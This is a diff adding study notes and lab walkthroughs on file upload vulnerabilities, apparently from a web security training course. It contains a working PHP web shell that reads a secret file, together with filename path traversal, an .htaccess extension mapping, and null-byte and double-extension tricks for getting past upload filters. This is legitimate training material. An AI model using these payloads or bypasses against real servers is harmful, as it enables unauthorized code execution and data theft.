@@ -265,21 +265,289 @@ You should also note that though you may send all of your requests to the same d
 
 ### Lab: Web shell upload via path traversal
 
+This lab contains a vulnerable image upload function. The server is configured to prevent execution of user-supplied files, but this restriction can be bypassed by exploiting a secondary vulnerability.
 
+<details>
+<summary>Lab details, screenshots & walkthrough 0.3</summary>
+
+To solve the lab, upload a basic PHP web shell and use it to exfiltrate the contents of the file `/home/carlos/secret`. Submit this secret using the button provided in the lab banner. You can log in to your own account using the following credentials:`wiener:peter`.
+
+**Screenshots:**
+
+![Login — wiener:peter](images/lab-0.3-web-shell-upload-via-path-traversal/01-login.png)
+
+![My Account — logged in as wiener](images/lab-0.3-web-shell-upload-via-path-traversal/02-my-account.png)
+
+![Payload folder — collect-secret.php](images/lab-0.3-web-shell-upload-via-path-traversal/03-payload-folder.png)
+
+![First upload — stored in avatars/](images/lab-0.3-web-shell-upload-via-path-traversal/04-first-upload-avatar-dir.png)
+
+![Burp — HTTP history](images/lab-0.3-web-shell-upload-via-path-traversal/05-http-history.png)
+
+![Repeater — POST /my-account/avatar](images/lab-0.3-web-shell-upload-via-path-traversal/06-repeater-post-avatar.png)
+
+![Request body — filename field](images/lab-0.3-web-shell-upload-via-path-traversal/07-request-body-filename.png)
+
+![Lab — not solved yet](images/lab-0.3-web-shell-upload-via-path-traversal/08-lab-not-solved.png)
+
+![Upload — avatars/collect-secret.php](images/lab-0.3-web-shell-upload-via-path-traversal/09-uploaded-collect-secret.png)
+
+![Burp — HTTP history (2)](images/lab-0.3-web-shell-upload-via-path-traversal/10-http-history-2.png)
+
+![Payload — collect-secret.php contents](images/lab-0.3-web-shell-upload-via-path-traversal/11-payload-editor.png)
+
+![Request — filename="../collect-secret.php"](images/lab-0.3-web-shell-upload-via-path-traversal/12-filename-traversal.png)
+
+![Response — Not Found](images/lab-0.3-web-shell-upload-via-path-traversal/13-response-not-found.png)
+
+![Burp — Decoder](images/lab-0.3-web-shell-upload-via-path-traversal/14-decoder.png)
+
+![Repeater — traversal upload (200)](images/lab-0.3-web-shell-upload-via-path-traversal/15-repeater-traversal-upload.png)
+
+![Repeater — GET /files/collect-secret.php](images/lab-0.3-web-shell-upload-via-path-traversal/16-get-files-collect-secret.png)
+
+![My Account — avatar view](images/lab-0.3-web-shell-upload-via-path-traversal/17-my-account-avatar.png)
+
+![404 — wrong path](images/lab-0.3-web-shell-upload-via-path-traversal/18-404-not-found.png)
+
+![Secret — file_get_contents output](images/lab-0.3-web-shell-upload-via-path-traversal/19-secret-extracted.png)
+
+![My Account — refresh](images/lab-0.3-web-shell-upload-via-path-traversal/20-my-account.png)
+
+![Lab solved](images/lab-0.3-web-shell-upload-via-path-traversal/21-lab-solved.png)
+
+##### Tutorial
+
+1. Log in with `wiener:peter` and open **My account**.
+2. Create the payload `collect-secret.php`:
+   ```php
+   <?php echo file_get_contents('/home/carlos/secret'); ?>
+   ```
+3. Intercept the avatar upload (`POST /my-account/avatar`) and send it to **Repeater**.
+4. Change the `filename` in the multipart body to use path traversal:
+   ```text
+   filename="../collect-secret.php"
+   ```
+5. Send the request — the file is stored outside `avatars/` (response `200`).
+6. Request `GET /files/collect-secret.php` — the PHP executes and returns the secret.
+7. Submit the secret in the lab banner — **lab solved**.
+
+##### Reference
+
+<details>
+<summary>3. Web Shell Upload via Path Traversal — Intigriti</summary>
+
+Platform: YouTube
+Video: https://www.youtube.com/watch?v=7mISCBhwcXM
+Purpose: 👩‍🎓👨‍🎓 Learn about File Upload vulnerabilities. This lab's server is configured to prevent execution of user-supplied files, but this restriction can be bypassed by exploiting a secondary vulnerability. To solve the lab, we'll upload a basic PHP web shell and use it to exfiltrate the contents of a "secret" file.
+
+</details>
+
+</details>
 
 ## Insufficient blacklisting of dangerous file types
 
+One of the more obvious ways of preventing users from uploading malicious scripts is to blacklist potentially dangerous file extensions like `.php`. The practice of blacklisting is inherently flawed as it's difficult to explicity block every possible file extension that could be used to execute code. Such blacklists can sometimes be bypassed by using lesser known, alternative file extensions that may still be executable, such as `.php5`, `.shtml`, and so on.
+
 ### Overriding the server configuration
+
+As we disccussed in the previous section, servers typically won't execute files unless they have been configured to do so. For example, before an Apache server will execute PHP files requested by a client, developers might have to add the following directives to their `/etc/apache2/apache2.conf` file:
+
+```
+LoadModule php_module /usr/lib/apache2/modules/libphp.so
+    AddType application/x-httpd-php .php
+```
+Many server also allow developers to create special configuration files within individual directories in order to override or add to one or more of the global settings. Apache servers, for example, will load a directory-specific configuration from a file called `.htaccess` if one is present.
+
+### Overring the server configuration - Continued
+
+Similarly, developers can make directory-specific configuration on IIS servers using a `web.config` file. This might include directives such as the following, which in this case allows JSON files to be served to users:
+
+```html
+<staticContent>
+    <mimeMap fileExtension=".json" mimeType="application/json" />
+    </staticContent>
+```
+Web servers use these kinds of configuration files when present, but you're not normally allowed to access them using HTTP requests. However, you may occasionally find servers that fail to stop you from uploading your own malicious configuration file. In this case, even if the file extension you need is blacklisted, you may be able to trick the server into mapping an arbitrary, custom file extension to an executable MIME type.
 
 ### Lab: Web shell upload via extension blacklist bypass
 
+This lab contains a vulnerable image upload function. Certain file extensions are blacklisted, but this defense can be bypassed due to a fundamental flaw in the configuration of this blacklist.
+
+<details>
+<summary>Lab details, screenshots & walkthrough 0.4</summary>
+
+To solve the lab, upload a basic PHP web shell, then use it to exfiltrate the contents of the file `/home/carlos/secret`. Submit this secret using the button provided in the lab banner. You can log in to your own account using the following credentials:`wiener:peter`
+
+>Hint: You need to upload two different files to solve this lab.
+
+**Screenshots:**
+
+![Login — wiener:peter](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/01-login.png)
+
+![My Account — logged in as wiener](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/02-my-account.png)
+
+![Payload folder](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/03-payload-folder.png)
+
+![My Account — refresh](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/04-my-account-2.png)
+
+![Upload — Sorry, php files are not allowed](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/05-php-not-allowed.png)
+
+![Burp — HTTP history](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/06-http-history.png)
+
+![Repeater — POST /my-account/avatar (php)](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/07-repeater-post-php.png)
+
+![Upload — avatars/.htaccess (200)](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/08-htaccess-upload.png)
+
+![Repeater — GET /files/avatars/.htaccess](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/09-get-htaccess.png)
+
+![403 — Forbidden](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/10-403-forbidden.png)
+
+![Upload — collect-secret.133t (200)](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/11-upload-133t.png)
+
+![Repeater — GET /files/avatars/collect-secret.133t](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/12-get-133t.png)
+
+![Secret — file_get_contents output](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/13-secret.png)
+
+![Submit solution — Answer](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/14-answer-submit.png)
+
+![Lab solved](images/lab-0.4-web-shell-upload-via-extension-blacklist-bypass/15-lab-solved.png)
+
+##### Tutorial
+
+1. Log in with `wiener:peter` and open **My account**.
+2. Try uploading `collect-secret.php` — the server rejects it (`Sorry, php files are not allowed`).
+3. Upload a custom `.htaccess` that maps an arbitrary extension to PHP:
+   ```apache
+   addType application/x-httpd-php .133t
+   ```
+4. Upload the web shell with that extension, `collect-secret.133t`:
+   ```php
+   <?php echo file_get_contents('/home/carlos/secret'); ?>
+   ```
+5. Request `GET /files/avatars/collect-secret.133t` — the `.htaccess` makes Apache run it as PHP.
+6. The response returns the secret — submit it in the lab banner — **lab solved**.
+
+##### Reference
+
+<details>
+<summary>4. Web Shell Upload via Denylist Bypass! — Intigriti</summary>
+
+Platform: YouTube
+Video: https://www.youtube.com/watch?v=b6R_DRT5CqQ
+Purpose: 👩‍🎓👨‍🎓 Learn about File Upload vulnerabilities. In this video, we are going to learn how we can bypass a denylist on an Apache web server.
+
+</details>
+
+</details>
+
 ### Obfuscating file extensions
+
+Even the most exhaustive blacklists can potentially be bypassed using classic obfuscation techniques. Let's say the validation code is case sensitive and fails to recognize that `exploit.pHp` is in fact a `.php` file. If the code that subsequently maps the file extension to a MIME type is not case sensitive, this discrepancy allows you to sneak malicious PHP files past validation that may eventually be executed by the server.
+
+You can also achieve similar results using the following techniques:
+
+- Provide multiple extensions. Depending on the algorithm used to parse the filename, the following file may be interpreted as either a PHP file or JPG image: `exploit.php.jpg`
+- Add trailing characters. Some components will strip or ignore trailing whitespaces, dots, and suchlike: `exploit.php`.
+- Try using the URL encoding (or double URL encoding) for dots, forward slashes, and backward slashes. If the value isn't decoded when validating the file extension, but is later decoded server-side, this can also allow you to upload malicious files that would otherwise be blocked: `exploit%2Ephp`.
+- Add semicolons or URL-encoded null byte characters before the file extenion. If validation is written in a high-level languange like PHP or Java, but server processes the file using lower-level functions in C/C++, for example, this can cause discrepancies in what i treated as the end of the filename: `exploit.asp;.jpg` or `exploit.asp%00.jpg`.
+- Try using multibyte unicode characters, which may be converted to null bytes and dots after unicode conversion or normalization. Sequence like `xC0 x2E`, `xC4 xAE` or `xC0 xAE` may be translated to `x2E` if the filename parsed as a UTF-8 string, but then converted to ASCII characters before being used in a path.
+
+### Obfuscating file extensions - Continued
+
+Other defenses involve stripping or replacing dangerous extensions to prevent the file from being executed. If this transformation isn't applied recursively, you can position the prohibited string in such a way that removing it still leaves behind a valid file extension. For example, consider what happens if you strip `.php` from the following filename:
+
+```
+exploit.p.php
+```
+This is just a small selection of the marry ways it's possible to obfuscate file extensions.
 
 ### Lab: Web shell upload via obfuscated file extension
 
+This lab contains a vulnerable image function. Certain file extensions are blacklisted, but this defense can be bypassed using a classic obfuscation tehcnique.
+
+<details>
+<summary>Lab details, screenshots & walkthrough 0.5</summary>
+
+To solve the lab, upload a basic PHP web shell, then use it to exfiltrate the contents of the file `/home/carlos/secret`. Submit this secret using the button provided in the lab banner. You can log in to your own account using the following credentials: `wiener:peter`.
+
+**Screenshots:**
+
+![Login — wiener:peter](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/01-login.png)
+
+![My Account — logged in as wiener](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/02-my-account.png)
+
+![Payload folder](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/03-payload-folder.png)
+
+![My Account — refresh](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/04-my-account-2.png)
+
+![Upload — Sorry, only JPG & PNG files are allowed](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/05-jpg-png-only.png)
+
+![Burp — HTTP history](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/06-http-history.png)
+
+![Repeater — POST /my-account/avatar (php)](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/07-repeater-post-php.png)
+
+![Upload — collect-secret.php.jpg (200)](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/08-upload-php-jpg.png)
+
+![Repeater — GET /files/avatars/collect-secret.php.jpg](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/09-get-php-jpg.png)
+
+![Not executed — .jpg served as image](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/10-not-executed.png)
+
+![Reference — ASCII table (%00 null byte)](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/11-ascii-table.png)
+
+![Upload — collect-secret.php%00.jpg (200)](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/12-upload-nullbyte.png)
+
+![Repeater — GET /files/avatars/collect-secret.php](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/13-get-php.png)
+
+![Secret — file_get_contents output](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/14-secret.png)
+
+![My Account — refresh](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/15-my-account-3.png)
+
+![Lab solved](images/lab-0.5-web-shell-upload-via-obfuscated-file-extension/16-lab-solved.png)
+
+##### Tutorial
+
+1. Log in with `wiener:peter` and open **My account**.
+2. Try uploading `collect-secret.php` — the server rejects it (`Sorry, only JPG & PNG files are allowed`).
+3. Obfuscate the extension so the blacklist only sees the trailing `.jpg`:
+   ```text
+   filename="collect-secret.php.jpg"
+   ```
+   The upload succeeds, but Apache serves it as an image (not executed).
+4. Use a null byte to truncate the saved filename back to `.php`:
+   ```text
+   filename="collect-secret.php%00.jpg"
+   ```
+5. Request `GET /files/avatars/collect-secret.php` — the file runs as PHP.
+6. The response returns the secret — submit it in the lab banner — **lab solved**.
+
+##### Reference
+
+<details>
+<summary>5. Web Shell Upload via Obfuscated File Extension — Intigriti</summary>
+
+Platform: YouTube
+Video: https://www.youtube.com/watch?v=GnUfp6z_Vu4
+Purpose: 👩‍🎓👨‍🎓 Learn about File Upload vulnerabilities. Certain file extensions are blacklisted in this lab, but this defense can be bypassed using a classic obfuscation technique. To solve the lab, we'll upload a basic PHP web shell and use it to exfiltrate the contents of a "secret" file.
+
+</details>
+
+</details>
+
 ## Flawed validation of the file's contents
 
+Instead of implicitly trusting the `Content-Type` specified in a request, more secure servers try to verify that the contents of the file actually match what is expected.
+
+In the case of an image upload function, the server might try to verify certain intrinsic properties of an image, such as its dimensions. If you try uploading a PHP script, for example, it won't have any dimensions at all. Therefore, the server can deduce that it can't possibly be an image, and reject the upload accordingly.
+
+## Flawed validation of the file's contents - Continued
+
+Similarly, certain file types may always contain a specific sequence of bytes in their header or footer. These can be used like a fingerprint or signature to determine whether the contents match the expected type. For example, JPEG files always begin with the bytes `FF D8 FF`.
+
+This is a much more robust way of validating the file type, but event this isn't foolproof. Using special tools, such as ExifTool, it can be trivial to create a polygot JPEGE file containing malicious code within its metadata.
+
 ### Lab: Remote code execution via polyglot web shell upload
+
 
 ## Exploiting file upload race conditions
 
